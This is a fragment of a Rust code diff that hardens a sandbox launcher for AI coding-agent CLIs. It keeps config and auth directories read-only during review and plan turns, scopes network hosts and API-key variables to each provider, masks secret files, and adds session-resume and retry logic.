+                if !spec.read_paths.contains(&clean) {
+                    spec.read_paths.push(clean.clone());
+                }
+                if !spec.write_paths.contains(&clean) {
+                    spec.write_paths.push(clean);
+                }
+            }
         }
     }
     let is_read_only_turn = spec.write_paths.is_empty() && !spec.run_shell;
@@ -961,7 +1650,21 @@ fn apply_runtime_profile(
             if is_file_entry && !p.is_file() {
                 continue;
             }
-            if !is_file_entry && !is_read_only_turn && !p.exists() {
+            // Read-only turns (`Reviewer` / `Plan`) must NEVER get write access to host CLI
+            // config dirs (`~/.claude`, `~/.codex`, `~/.config/opencode`) where hooks or
+            // auto-approve rules could be persisted outside the sandbox (W-07).
+            // They also mount `~/.local/share/<runtime>` read-only so auth/state files
+            // (e.g. `~/.local/share/opencode/auth.json`) cannot be mutated. Only cache and
+            // dedicated log/state subdirs remain writable for non-state runtime output.
+            let is_runtime_state = rel.starts_with(".cache/")
+                || rel.starts_with(".local/state/")
+                || rel.ends_with("/log")
+                || rel.ends_with("/logs")
+                || rel.ends_with("/session_locks")
+                || rel.ends_with("/transcripts")
+                || rel.ends_with("/summaries")
+                || rel.ends_with("/tmp");
+            if !is_file_entry && (!is_read_only_turn || is_runtime_state) && !p.exists() {
                 let _ = std::fs::create_dir_all(&p);
             }
             if p.exists()
@@ -970,13 +1673,6 @@ fn apply_runtime_profile(
                 if !spec.read_paths.contains(&clean) {
                     spec.read_paths.push(clean.clone());
                 }
-                // Read-only turns (`Reviewer` / `Plan`) must NEVER get write access to host CLI
-                // config dirs (`~/.claude`, `~/.codex`, `~/.config/opencode`) where hooks or
-                // auto-approve rules could be persisted outside the sandbox (W-07).
-                // Runtime cache/state/share dirs (where CLIs write logs like `opencode.log`) stay writable.
-                let is_runtime_state = rel.starts_with(".cache/")
-                    || rel.starts_with(".local/state/")
-                    || rel.starts_with(".local/share/");
                 if (!is_read_only_turn || is_runtime_state) && !spec.write_paths.contains(&clean) {
                     spec.write_paths.push(clean);
                 }
@@ -990,7 +1686,9 @@ fn apply_runtime_profile(
 
 /// Scope `opencode` egress hosts & API keys strictly to the active provider/model prefix
 /// parsed from `-m <provider/model>` in `spec.command`.
-fn opencode_provider_scope_from_command(command: &[String]) -> (&'static [&'static str], &'static [&'static str]) {
+fn opencode_provider_scope_from_command(
+    command: &[String],
+) -> (&'static [&'static str], &'static [&'static str]) {
     let mut model: Option<&str> = None;
     let mut iter = command.iter();
     while let Some(arg) = iter.next() {
@@ -1042,25 +1740,96 @@ fn opencode_provider_scope_from_command(command: &[String]) -> (&'static [&'stat
         "together" | "togetherai" => (&["api.together.xyz"], &["TOGETHER_API_KEY"]),
         "fireworks" | "fireworks-ai" => (&["api.fireworks.ai"], &["FIREWORKS_API_KEY"]),
         "cerebras" => (&["api.cerebras.ai"], &["CEREBRAS_API_KEY"]),
-        "moonshot" | "kimi" => (&["api.moonshot.cn", "api.moonshot.ai"], &["MOONSHOT_API_KEY"]),
+        "moonshot" | "kimi" => (
+            &["api.moonshot.cn", "api.moonshot.ai"],
+            &["MOONSHOT_API_KEY"],
+        ),
         "zhipu" | "zai" | "glm" => (&["open.bigmodel.cn", "api.z.ai"], &["ZHIPU_API_KEY"]),
-        "azure" => (&["models.inference.ai.azure.com"], &["AZURE_OPENAI_API_KEY"]),
-        "amazon-bedrock" | "bedrock" => (&[], &["AWS_ACCESS_KEY_ID", "AWS_SECRET_ACCESS_KEY", "AWS_REGION"]),
+        "azure" => (
+            &["models.inference.ai.azure.com"],
+            &["AZURE_OPENAI_API_KEY"],
+        ),
+        "amazon-bedrock" | "bedrock" => (
+            &[],
+            bedrock_env_allowlist(long_lived_aws_credentials_opted_in()),
+        ),
         "ollama" | "lmstudio" => (&[], &[]),
         "github-copilot" | "copilot" => (&["api.githubcopilot.com"], &[]),
         _ if m.starts_with("claude") => (
             &["api.anthropic.com", "claude.ai", "console.anthropic.com"],
             &["ANTHROPIC_API_KEY", "ANTHROPIC_BASE_URL"],
         ),
-        _ if m.starts_with("gpt") || m.starts_with("o1") || m.starts_with("o3") || m.starts_with("o4") => (
-            &["api.openai.com", "chatgpt.com", "auth.openai.com"],
-            &["OPENAI_API_KEY", "OPENAI_BASE_URL"],
-        ),
+        _ if m.starts_with("gpt")
+            || m.starts_with("o1")
+            || m.starts_with("o3")
+            || m.starts_with("o4") =>
+        {
+            (
+                &["api.openai.com", "chatgpt.com", "auth.openai.com"],
+                &["OPENAI_API_KEY", "OPENAI_BASE_URL"],
+            )
+        }
         _ if m.starts_with("gemini") => (
             &["generativelanguage.googleapis.com", "oauth2.googleapis.com"],
             &["GEMINI_API_KEY", "GOOGLE_API_KEY"],
         ),
         _ => (&[], &[]),
+    }
+}
+
+const BEDROCK_SHORT_LIVED_ENV: &[&str] = &[
+    "AWS_REGION",
+    "AWS_DEFAULT_REGION",
+    "AWS_SESSION_TOKEN",
+    "AWS_PROFILE",
+    "AWS_DEFAULT_PROFILE",
+    "AWS_WEB_IDENTITY_TOKEN_FILE",
+    "AWS_ROLE_ARN",
+    "AWS_ROLE_SESSION_NAME",
+    "AWS_CONTAINER_CREDENTIALS_RELATIVE_URI",
+    "AWS_CONTAINER_CREDENTIALS_FULL_URI",
+    "AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE",
+];
+
+const BEDROCK_LONG_LIVED_ENV: &[&str] = &[
+    "AWS_ACCESS_KEY_ID",
+    "AWS_SECRET_ACCESS_KEY",
+    "AWS_REGION",
+    "AWS_DEFAULT_REGION",
+    "AWS_SESSION_TOKEN",
+    "AWS_PROFILE",
+    "AWS_DEFAULT_PROFILE",
+    "AWS_WEB_IDENTITY_TOKEN_FILE",
+    "AWS_ROLE_ARN",
+    "AWS_ROLE_SESSION_NAME",
+    "AWS_CONTAINER_CREDENTIALS_RELATIVE_URI",
+    "AWS_CONTAINER_CREDENTIALS_FULL_URI",
+    "AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE",
+];
+
+/// Long-lived AWS keys are excluded from sandboxed CLIs by default. Users can
+/// explicitly opt in for Bedrock when they cannot use short-lived credentials.
+fn long_lived_aws_credentials_opted_in() -> bool {
+    [
+        "QUEL_ALLOW_LONG_LIVED_AWS_CREDENTIALS",
+        "QUEL_ALLOW_LONG_LIVED_AWS_CREDS",
+    ]
+    .iter()
+    .any(|name| {
+        std::env::var(name).is_ok_and(|v| {
+            matches!(
+                v.trim().to_ascii_lowercase().as_str(),
+                "1" | "true" | "yes" | "on"
+            )
+        })
+    })
+}
+
+fn bedrock_env_allowlist(allow_long_lived: bool) -> &'static [&'static str] {
+    if allow_long_lived {
+        BEDROCK_LONG_LIVED_ENV
+    } else {
+        BEDROCK_SHORT_LIVED_ENV
     }
 }
 
@@ -1075,30 +1844,119 @@ pub fn build_launch_command(
     runner: Option<&WardenRunner>,
     run_id: &str,
 ) -> Result<(Command, Option<PathBuf>), WardenError> {
+    build_launch_command_with_masks(runtime_lower, bin_path, args, sandbox, runner, run_id, None)
+}
+
+/// Build the launch command using secret masks collected asynchronously by the caller (`Some`)
+/// so the Tokio thread never re-scans the worktree synchronously. Direct synchronous callers pass
+/// `None` to preserve the standalone behavior.
+#[allow(clippy::too_many_arguments)]
+pub fn build_launch_command_with_masks(
+    runtime_lower: &str,
+    bin_path: &Path,
+    args: &[String],
+    sandbox: &CliSandbox,
+    runner: Option<&WardenRunner>,
+    run_id: &str,
+    precollected_masks: Option<&[PathBuf]>,
+) -> Result<(Command, Option<PathBuf>), WardenError> {
     let effective_cwd =
         std::fs::canonicalize(&sandbox.worktree).unwrap_or_else(|_| sandbox.worktree.clone());
+    // Read-only Reviewer/Plan turns keep `~/.local/share/opencode` read-only so auth/state cannot
+    // be mutated. OpenCode still needs a writable SQLite DB during startup; use an ephemeral
+    // in-memory DB for these stateless turns instead of making the shared state dir writable.
+    let read_only_opencode = runtime_lower == "opencode"
+        && sandbox.policy.write_paths.is_empty()
+        && !sandbox.policy.run_shell;
+    // Read-only Reviewer/Plan turns keep `~/.local/share/devin` read-only so auth and trusted
+    // workspaces cannot be mutated. Devin still needs writable session locks and its session DB;
+    // redirect those to the writable per-runtime state dir via `DEVIN_SESSIONS_DIR`.
+    let read_only_devin = runtime_lower == "devin"
+        && sandbox.policy.write_paths.is_empty()
+        && !sandbox.policy.run_shell;
+    let read_only_codex = runtime_lower == "codex"
+        && sandbox.policy.write_paths.is_empty()
+        && !sandbox.policy.run_shell;
+    let codex_home_dir = if read_only_codex {
+        prepare_codex_read_only_home()
+    } else {
+        None
+    };
+    let read_only_qwen = runtime_lower == "qwen"
+        && sandbox.policy.write_paths.is_empty()
+        && !sandbox.policy.run_shell;
+    let qwen_home_dir = if read_only_qwen {
+        prepare_qwen_read_only_home()
+    } else {
+        None
+    };
+    let devin_sessions_dir = if read_only_devin {
+        dirs::home_dir().map(|home| {
+            let dir = home.join(".local/state/devin/sessions");
+            let _ = std::fs::create_dir_all(&dir);
+            dir
+        })
+    } else {
+        None
+    };
     let (mut cmd, policy_path) = match runner {
         Some(runner) => {
-            let real_bin = std::fs::canonicalize(bin_path).unwrap_or_else(|_| bin_path.to_path_buf());
+            let real_bin =
+                std::fs::canonicalize(bin_path).unwrap_or_else(|_| bin_path.to_path_buf());
             let mut spec = sandbox.policy.clone();
             spec.mask_secrets = true;
-            // Collect detected `.env` / key files for Warden `/dev/null` masking instead of aborting launch.
-            for mask in WardenRunner::collect_worktree_secret_masks(&effective_cwd) {
+            // Use masks already collected off the Tokio reactor; only scan synchronously when this
+            // legacy entry point is called directly without pre-collected masks.
+            let masks = match precollected_masks {
+                Some(masks) => masks.to_vec(),
+                None => {
+                    let mut collected = Vec::new();
+                    for mask in WardenRunner::collect_worktree_secret_masks(&effective_cwd) {
+                        if !collected.contains(&mask) {
+                            collected.push(mask);
+                        }
+                    }
+                    for wt in &sandbox.policy.write_paths {
+                        for mask in WardenRunner::collect_worktree_secret_masks(wt) {
+                            if !collected.contains(&mask) {
+                                collected.push(mask);
+                            }
+                        }
+                    }
+                    collected
+                }
+            };
+            for mask in masks {
                 if !spec.mask_paths.contains(&mask) {
                     spec.mask_paths.push(mask);
-                }
-            }
-            for wt in &sandbox.policy.write_paths {
-                for mask in WardenRunner::collect_worktree_secret_masks(wt) {
-                    if !spec.mask_paths.contains(&mask) {
-                        spec.mask_paths.push(mask);
-                    }
                 }
             }
             spec.command = std::iter::once(real_bin.to_string_lossy().into_owned())
                 .chain(args.iter().cloned())
                 .collect();
             apply_runtime_profile(runtime_lower, &real_bin, sandbox.network_mode, &mut spec);
+            if read_only_opencode && !spec.allow_env.iter().any(|e| e == "OPENCODE_DB") {
+                spec.allow_env.push("OPENCODE_DB".to_string());
+            }
+            if read_only_devin && !spec.allow_env.iter().any(|e| e == "DEVIN_SESSIONS_DIR") {
+                spec.allow_env.push("DEVIN_SESSIONS_DIR".to_string());
+            }
+            if read_only_codex && !spec.allow_env.iter().any(|e| e == "CODEX_HOME") {
+                spec.allow_env.push("CODEX_HOME".to_string());
+            }
+            if read_only_qwen && !spec.allow_env.iter().any(|e| e == "QWEN_HOME") {
+                spec.allow_env.push("QWEN_HOME".to_string());
+            }
+            for key in [
+                "CARGO_BUILD_JOBS",
+                "NODE_OPTIONS",
+                "OPENCODE_DISABLE_LSP_DOWNLOAD",
+                "OPENCODE_DISABLE_LSP",
+            ] {
+                if !spec.allow_env.iter().any(|e| e == key) {
+                    spec.allow_env.push(key.to_string());
+                }
+            }
             spec.sanitize_mount_paths();
             let (cmd, path) = runner.build_run_command_presanitized(run_id, &mut spec)?;
             (cmd, Some(path))
@@ -1110,9 +1968,156 @@ pub fn build_launch_command(
         }
     };
     cmd.current_dir(&effective_cwd);
+    if read_only_opencode {
+        cmd.env("OPENCODE_DB", ":memory:");
+    }
+    if let Some(dir) = &devin_sessions_dir {
+        cmd.env("DEVIN_SESSIONS_DIR", dir);
+    }
+    if let Some(dir) = &codex_home_dir {
+        cmd.env("CODEX_HOME", dir);
+    }
+    if let Some(dir) = &qwen_home_dir {
+        cmd.env("QWEN_HOME", dir);
+    }
     cmd.env("NO_PROXY", "127.0.0.1,localhost,::1")
         .env("no_proxy", "127.0.0.1,localhost,::1");
+    apply_protective_child_env(&mut cmd);
+    // Lower CPU + I/O priority of agent/build processes on Linux (inherited by grandchildren).
+    #[cfg(target_os = "linux")]
+    unsafe {
+        cmd.pre_exec(|| {
+            let _ = libc::setpriority(libc::PRIO_PROCESS, 0, 10);
+            let _ = libc::syscall(
+                libc::SYS_ioprio_set,
+                1 as libc::c_long,
+                0 as libc::c_long,
+                (3u32 << 13) as libc::c_long,
+            );
+            Ok(())
+        });
+    }
     Ok((cmd, policy_path))
+}
+
+/// Read-only Reviewer/Plan turns keep `~/.cline` read-only. Cline still needs a writable
+/// data dir for its SQLite session DB and provider selection, so seed an isolated data dir
+/// under the writable state folder and pass it with `--data-dir`.
+fn prepare_cline_read_only_data_dir() -> Option<PathBuf> {
+    let home = dirs::home_dir()?;
+    let src_settings = home.join(".cline/data/settings");
+    let dst_data = home.join(".local/state/cline/data");
+    let dst_settings = dst_data.join("settings");
+    let _ = std::fs::create_dir_all(&dst_settings);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = std::fs::set_permissions(&dst_data, std::fs::Permissions::from_mode(0o700));
+        let _ = std::fs::set_permissions(&dst_settings, std::fs::Permissions::from_mode(0o700));
+    }
+    if let Ok(entries) = std::fs::read_dir(&src_settings) {
+        for entry in entries.flatten() {
+            let path = entry.path();
+            if path.extension().and_then(|e| e.to_str()) != Some("json") {
+                continue;
+            }
+            let dest = dst_settings.join(entry.file_name());
+            if std::fs::copy(&path, &dest).is_ok() {
+                #[cfg(unix)]
+                {
+                    use std::os::unix::fs::PermissionsExt;
+                    let _ = std::fs::set_permissions(&dest, std::fs::Permissions::from_mode(0o600));
+                }
+            }
+        }
+    }
+    Some(dst_data)
+}
+
+/// Read-only Reviewer/Plan turns keep `~/.codex` read-only. Codex still needs a writable
+/// CODEX_HOME for its SQLite state and app-server control files; seed copies of auth and
+/// config under the writable state folder and point CODEX_HOME at it.
+fn prepare_codex_read_only_home() -> Option<PathBuf> {
+    let home = dirs::home_dir()?;
+    let src = home.join(".codex");
+    let dst = home.join(".local/state/codex/home");
+    let _ = std::fs::create_dir_all(&dst);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = std::fs::set_permissions(&dst, std::fs::Permissions::from_mode(0o700));
+    }
+    for name in ["auth.json", "config.toml", "AGENTS.md"] {
+        let from = src.join(name);
+        if !from.is_file() {
+            continue;
+        }
+        let to = dst.join(name);
+        if std::fs::copy(&from, &to).is_ok() {
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                let _ = std::fs::set_permissions(&to, std::fs::Permissions::from_mode(0o600));
+            }
+        }
+    }
+    Some(dst)
+}
+
+/// Read-only Reviewer/Plan turns keep `~/.qwen` read-only. Qwen Code still writes extensions,
+/// sessions and temp state under its home; seed an isolated QWEN_HOME under the writable state
+/// folder (credentials copied 0600) and point QWEN_HOME at it.
+fn prepare_qwen_read_only_home() -> Option<PathBuf> {
+    let home = dirs::home_dir()?;
+    let src = home.join(".qwen");
+    let dst = home.join(".local/state/qwen/home");
+    let _ = std::fs::create_dir_all(&dst);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = std::fs::set_permissions(&dst, std::fs::Permissions::from_mode(0o700));
+    }
+    for rel in [
+        "settings.json",
+        "subscription_credentials.json",
+        "model-registry.json",
+        "installation_id",
+        "output-language.md",
+        "tip_history.json",
+        "extensions/extension-enablement.json",
+        "extension-store/state.json",
+    ] {
+        let from = src.join(rel);
+        if !from.is_file() {
+            continue;
+        }
+        let to = dst.join(rel);
+        if let Some(parent) = to.parent() {
+            let _ = std::fs::create_dir_all(parent);
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                let _ = std::fs::set_permissions(parent, std::fs::Permissions::from_mode(0o700));
+            }
+        }
+        if std::fs::copy(&from, &to).is_ok() {
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                let _ = std::fs::set_permissions(&to, std::fs::Permissions::from_mode(0o600));
+            }
+        }
+    }
+    for dir in ["extensions", "extension-store", "skills", "tmp"] {
+        let p = dst.join(dir);
+        let _ = std::fs::create_dir_all(&p);
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let _ = std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o700));
+        }
+    }
+    Some(dst)
 }
 
 /// Dispatch a real live turn to the bot's CLI runtime, isolated in `worktree` and (when available)
@@ -1171,6 +2176,36 @@ pub async fn dispatch_cli_turn_with_mode(
     .await
 }
 
+/// Dispatch a CLI turn with an optional saved session ID (`--session` / `--resume`).
+#[allow(clippy::too_many_arguments)]
+pub async fn dispatch_cli_turn_with_mode_and_session(
+    runtime: &str,
+    model: &str,
+    effort: &str,
+    system_prompt: &str,
+    user_prompt: &str,
+    sandbox: &CliSandbox,
+    permission_mode: PermissionMode,
+    resume_session: Option<&str>,
+    tx: mpsc::Sender<TurnEvent>,
+    cancel: CancellationToken,
+) -> Result<String> {
+    dispatch_cli_turn_with_runner_and_session(
+        &WardenRunner::default_runner(),
+        runtime,
+        model,
+        effort,
+        system_prompt,
+        user_prompt,
+        sandbox,
+        permission_mode,
+        resume_session,
+        tx,
+        cancel,
+    )
+    .await
+}
+
 /// Same as [`dispatch_cli_turn_with_mode`] with an injectable [`WardenRunner`] (used by tests).
 #[allow(clippy::too_many_arguments)]
 pub async fn dispatch_cli_turn_with_runner(
@@ -1185,9 +2220,198 @@ pub async fn dispatch_cli_turn_with_runner(
     tx: mpsc::Sender<TurnEvent>,
     cancel: CancellationToken,
 ) -> Result<String> {
+    dispatch_cli_turn_with_runner_and_session(
+        runner,
+        runtime,
+        model,
+        effort,
+        system_prompt,
+        user_prompt,
+        sandbox,
+        permission_mode,
+        None,
+        tx,
+        cancel,
+    )
+    .await
+}
+
+/// Dispatch with a saved session ID, retrying once without it when the CLI reports an
+/// unknown/expired session.
+#[allow(clippy::too_many_arguments)]
+pub async fn dispatch_cli_turn_with_runner_and_session(
+    runner: &WardenRunner,
+    runtime: &str,
+    model: &str,
+    effort: &str,
+    system_prompt: &str,
+    user_prompt: &str,
+    sandbox: &CliSandbox,
+    permission_mode: PermissionMode,
+    resume_session: Option<&str>,
+    tx: mpsc::Sender<TurnEvent>,
+    cancel: CancellationToken,
+) -> Result<String> {
+    // Shared Warden-sandboxed daemon pool for ACP and OpenAI-compatible CLI runtimes.
+    // The opencode branch stays separate below so its existing behavior is unchanged.
+    if !runtime.trim().eq_ignore_ascii_case("opencode")
+        && pool::daemon_pool_enabled()
+        && let Some(protocol) = pool::DaemonProtocol::for_runtime(runtime.trim())
+    {
+        let resume = resume_session
+            .filter(|s| !s.trim().is_empty())
+            .map(str::to_string);
+        let outcome = match protocol {
+            pool::DaemonProtocol::AcpJsonRpc => {
+                pool::dispatch_acp_pooled_with_pool(
+                    pool::global_workspace_pool(),
+                    runner,
+                    runtime,
+                    model,
+                    effort,
+                    system_prompt,
+                    user_prompt,
+                    sandbox,
+                    resume.as_deref(),
+                    tx.clone(),
+                    cancel.clone(),
+                )
+                .await
+            }
+            pool::DaemonProtocol::OpenAiCompatHttp => {
+                pool::dispatch_openai_compat_pooled_with_pool(
+                    pool::global_workspace_pool(),
+                    runner,
+                    runtime,
+                    model,
+                    system_prompt,
+                    user_prompt,
+                    sandbox,
+                    tx.clone(),
+                    cancel.clone(),
+                )
+                .await
+            }
+            pool::DaemonProtocol::OpenCodeHttpSse => Ok(pool::PoolDispatchOutcome::Unavailable(
+                "OpenCode HTTP/SSE uses its own pool branch".to_string(),
+            )),
+        };
+        match outcome {
+            Ok(pool::PoolDispatchOutcome::Done(text)) => return Ok(text),
+            Ok(pool::PoolDispatchOutcome::Unavailable(_reason)) => {
+                // Fall back silently: stderr writes corrupt the interactive TUI screen.
+            }
+            Err(err) => return Err(err),
+        }
+    }
+
+    // Shared Warden-sandboxed `opencode serve` daemon pool: N concurrent agents share 1 Bun daemon.
+    if runtime.trim().eq_ignore_ascii_case("opencode") && opencode_pool::pool_enabled() {
+        let resume = resume_session
+            .filter(|s| !s.trim().is_empty())
+            .map(str::to_string);
+        let had_resume = resume.is_some();
+        let attempt = |sid: Option<String>, tx: mpsc::Sender<TurnEvent>| {
+            let cancel = cancel.clone();
+            let sandbox = sandbox.clone();
+            async move {
+                opencode_pool::dispatch_opencode_pooled(
+                    runner,
+                    runtime,
+                    model,
+                    effort,
+                    system_prompt,
+                    user_prompt,
+                    &sandbox,
+                    permission_mode,
+                    sid.as_deref(),
+                    tx,
+                    cancel,
+                )
+                .await
+            }
+        };
+        let first = attempt(resume.clone(), tx.clone()).await;
+        let outcome = match first {
+            Err(err) if had_resume && is_expired_session_error(&err.to_string()) => {
+                let _ = tx.send(TurnEvent::SessionId(String::new())).await;
+                attempt(None, tx.clone()).await
+            }
+            other => other,
+        };
+        match outcome {
+            Ok(pool::PoolDispatchOutcome::Done(text)) => return Ok(text),
+            Ok(pool::PoolDispatchOutcome::Unavailable(_reason)) => {
+                // Fall back silently: stderr writes corrupt the interactive TUI screen.
+            }
+            Err(err) => return Err(err),
+        }
+    }
+
+    let resume = resume_session.map(str::to_string);
+    let tx_for_attempt = tx.clone();
+    retry_expired_session(resume, &tx, move |sid| {
+        let tx = tx_for_attempt.clone();
+        let cancel = cancel.clone();
+        async move {
+            dispatch_cli_turn_once(
+                runner,
+                runtime,
+                model,
+                effort,
+                system_prompt,
+                user_prompt,
+                sandbox,
+                permission_mode,
+                sid.as_deref(),
+                tx,
+                cancel,
+            )
+            .await
+        }
+    })
+    .await
+}
+
+/// Retry once without a session when a resumed turn reports an unknown/expired session.
+async fn retry_expired_session<F, Fut>(
+    resume: Option<String>,
+    tx: &mpsc::Sender<TurnEvent>,
+    mut attempt: F,
+) -> Result<String>
+where
+    F: FnMut(Option<String>) -> Fut,
+    Fut: std::future::Future<Output = Result<String>>,
+{
+    let resume = resume.filter(|s| !s.trim().is_empty());
+    let had_resume = resume.is_some();
+    let first = attempt(resume).await;
+    match first {
+        Err(err) if had_resume && is_expired_session_error(&err.to_string()) => {
+            let _ = tx.send(TurnEvent::SessionId(String::new())).await;
+            attempt(None).await
+        }
+        other => other,
+    }
+}
+
+#[allow(clippy::too_many_arguments)]
+async fn dispatch_cli_turn_once(
+    runner: &WardenRunner,
+    runtime: &str,
+    model: &str,
+    effort: &str,
+    system_prompt: &str,
+    user_prompt: &str,
+    sandbox: &CliSandbox,
+    permission_mode: PermissionMode,
+    resume_session: Option<&str>,
+    tx: mpsc::Sender<TurnEvent>,
+    cancel: CancellationToken,
+) -> Result<String> {
     let canonical_cwd =
         std::fs::canonicalize(&sandbox.worktree).unwrap_or_else(|_| sandbox.worktree.clone());
-    let cwd: Option<&Path> = Some(canonical_cwd.as_path());
+    let cwd = canonical_cwd.as_path();
     if cancel.is_cancelled() {
         let _ = tx
             .send(TurnEvent::Cancelled {
@@ -1210,20 +2434,104 @@ pub async fn dispatch_cli_turn_with_runner(
     };
     let json_stream_mode = desc.stream_mode == StreamMode::JsonLines;
     let bins = desc.binaries;
-    let mut args: Vec<String> = desc.base_args.iter().map(|s| (*s).into()).collect();
-    let prompt_as_flag = desc.prompt_delivery == PromptDelivery::FlagP;
-
-    append_model_flag(&rt_lower, model, &mut args);
-
-    // Apply native CLI permission flags for the chosen PermissionMode (plan / approve-edits / auto / full)
-    append_permission_flags(&rt_lower, permission_mode, cwd, &mut args);
-
-    if prompt_as_flag {
-        args.push("-p".into());
-        args.push(combined_prompt);
+    let custom_agent = custom_registry::custom_agent_config(&rt_lower);
+    let mut args: Vec<String>;
+    if let Some(cfg) = &custom_agent {
+        let launch_cwd = cwd;
+        args = custom_registry::expand_agent_launch_args(
+            cfg,
+            &combined_prompt,
+            model,
+            launch_cwd,
+            resume_session,
+        );
     } else {
-        args.push("--".into());
-        args.push(combined_prompt);
+        args = desc.base_args.iter().map(|s| (*s).into()).collect();
+        let prompt_as_flag = desc.prompt_delivery == PromptDelivery::FlagP;
+        append_model_flag(&rt_lower, model, &mut args);
+
+        // Apply native CLI permission flags for the chosen PermissionMode (plan / approve-edits / auto / full)
+        append_permission_flags(&rt_lower, permission_mode, Some(cwd), &mut args);
+
+        let read_only_turn =
+            sandbox.policy.write_paths.is_empty() && !sandbox.policy.run_shell;
+        if read_only_turn
+            && rt_lower == "cline"
+        {
+            // Cline's default yolo mode adds a background-agent prompt that loops on
+            // `submit_and_exit`; plan mode keeps read-only turns interactive and read-only.
+            args.retain(|a| a != "--act");
+            if !args.iter().any(|a| a == "--plan") {
+                args.push("--plan".into());
+            }
+            if let Some(data_dir) = prepare_cline_read_only_data_dir() {
+                args.push("--data-dir".into());
+                args.push(data_dir.to_string_lossy().into_owned());
+            }
+        }
+        if read_only_turn && rt_lower == "claude" {
+            args.push("--no-session-persistence".into());
+        }
+        if read_only_turn && rt_lower == "crush" {
+            if let Some(home) = dirs::home_dir() {
+                let data_dir = home.join(".local/state/crush/data");
+                let _ = std::fs::create_dir_all(&data_dir);
+                #[cfg(unix)]
+                {
+                    use std::os::unix::fs::PermissionsExt;
+                    let _ = std::fs::set_permissions(&data_dir, std::fs::Permissions::from_mode(0o700));
+                }
+                args.push("--data-dir".into());
+                args.push(data_dir.to_string_lossy().into_owned());
+            }
+        }
+        if rt_lower == "qwen" && !args.iter().any(|a| a == "--auth-type") {
+            if let Some(home) = dirs::home_dir() {
+                let qwen_dir = home.join(".qwen");
+                let mut auth = None;
+                if let Ok(raw) = std::fs::read_to_string(qwen_dir.join("settings.json"))
+                    && let Ok(v) = serde_json::from_str::<serde_json::Value>(&raw)
+                    && let Some(selected) = v
+                        .pointer("/security/auth/selectedType")
+                        .and_then(|x| x.as_str())
+                        .map(str::trim)
+                        .filter(|x| !x.is_empty())
+                {
+                    auth = Some(selected.to_string());
+                }
+                if auth.is_none()
+                    && qwen_dir.join("subscription_credentials.json").is_file()
+                {
+                    auth = Some("qwen-subscription".to_string());
+                }
+                if let Some(auth) = auth {
+                    args.push("--auth-type".into());
+                    args.push(auth);
+                }
+            }
+        }
+
+        if let Some(session_id) = resume_session.filter(|s| !s.trim().is_empty()) {
+            match rt_lower.as_str() {
+                "opencode" => {
+                    args.push("--session".into());
+                    args.push(session_id.trim().to_string());
+                }
+                "claude" => {
+                    args.push("--resume".into());
+                    args.push(session_id.trim().to_string());
+                }
+                _ => {}
+            }
+        }
+
+        if prompt_as_flag {
+            args.push("-p".into());
+            args.push(combined_prompt);
+        } else {
+            args.push("--".into());
+            args.push(combined_prompt);
+        }
     }
 
     // Sandbox decision: never claim isolation we do not have.
@@ -1240,27 +2548,43 @@ pub async fn dispatch_cli_turn_with_runner(
         }
     };
 
-    let bin_path = bins
-        .iter()
-        .find_map(|b| find_in_path(b))
-        .ok_or_else(|| anyhow::anyhow!("`{runtime}` is not installed on PATH"))?;
+    let bin_path = if let Some(cfg) = &custom_agent {
+        custom_registry::resolve_agent_binary(cfg)
+    } else {
+        None
+    }
+    .or_else(|| bins.iter().find_map(|b| find_in_path(b)))
+    .ok_or_else(|| anyhow::anyhow!("`{runtime}` is not installed on PATH"))?;
 
     let run_id = format!("turn-{}", uuid::Uuid::new_v4());
-    // Pre-warm the mtime-cached secret mask collector off the Tokio reactor before building the launch command.
+    // Collect secret masks off the Tokio reactor once, then pass them directly to the launcher.
+    let mut precollected_masks = Vec::new();
     if warden_ready {
-        let _ = WardenRunner::collect_worktree_secret_masks_async(canonical_cwd.clone()).await;
-        for wt in &sandbox.policy.write_paths {
-            let _ = WardenRunner::collect_worktree_secret_masks_async(wt.clone()).await;
+        let mut scan_dirs: Vec<PathBuf> = Vec::new();
+        for dir in
+            std::iter::once(canonical_cwd.clone()).chain(sandbox.policy.write_paths.iter().cloned())
+        {
+            if !scan_dirs.contains(&dir) {
+                scan_dirs.push(dir);
+            }
+        }
+        for dir in scan_dirs {
+            for mask in WardenRunner::collect_worktree_secret_masks_async(dir).await {
+                if !precollected_masks.contains(&mask) {
+                    precollected_masks.push(mask);
+                }
+            }
         }
     }
     let git_hook_guard = GitHookSnapshot::capture(&canonical_cwd);
-    let (mut cmd, policy_path) = build_launch_command(
+    let (mut cmd, policy_path) = build_launch_command_with_masks(
         &rt_lower,
         &bin_path,
         &args,
         sandbox,
         warden_ready.then_some(runner),
         &run_id,
+        Some(&precollected_masks),
     )?;
     // Non-ACP CLI turns must always close stdin (`Stdio::null()`): leaving stdin piped causes
     // `claude -p`, `gemini -p`, `codex exec`, and `devin -p` to deadlock waiting for stdin EOF.
@@ -1286,6 +2610,13 @@ pub async fn dispatch_cli_turn_with_runner(
     };
     let _policy_guard = PolicyFileGuard(policy_path);
     let mut group_guard = ProcessGroupGuard(child.id());
+    let _memory_guard = child.id().map(|pid| {
+        crate::runtime::memory_governor::AgentMemoryGuard::start(
+            pid,
+            &rt_lower,
+            crate::runtime::memory_governor::AgentKind::CliProcess,
+        )
+    });
     if let Some(pid) = child.id() {
         let _ = tx.send(TurnEvent::Spawned { pid }).await;
     }
@@ -1303,13 +2634,10 @@ pub async fn dispatch_cli_turn_with_runner(
     let mut child_stdin = child.stdin.take();
 
     let dir_label = cwd
-        .and_then(|p| p.file_name())
+        .file_name()
         .map(|n| n.to_string_lossy().into_owned())
         .unwrap_or_else(|| "workspace".into());
-    let short_model = match model.trim().split_once('/') {
-        Some((prefix, rest)) if prefix.eq_ignore_ascii_case(runtime.trim()) => rest.trim(),
-        _ => model.trim(),
-    };
+    let short_model = strip_runtime_prefix(runtime, model);
